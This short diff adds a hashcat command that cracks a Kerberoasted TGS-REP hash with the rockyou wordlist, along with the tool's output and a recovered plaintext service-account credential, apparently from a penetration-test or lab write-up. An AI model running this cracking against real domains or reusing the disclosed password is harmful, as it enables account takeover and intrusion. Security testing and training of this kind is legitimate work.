@@ -1,0 +1,7 @@
+hashcat -m 13100 -a 0 kerberoast_svc_backup.hash /usr/share/wordlists/rockyou.txt --force -O
+Status...........: Cracked
+Hash.Mode........: 13100 (Kerberos 5, etype 23, TGS-REP)
+Recovered........: 1/1 (100.00%) Digests
+Result: <REDACTED_TGS_HASH>:ibm.2000
+
+Recovered credential: SERN\svc_backup : ibm.2000
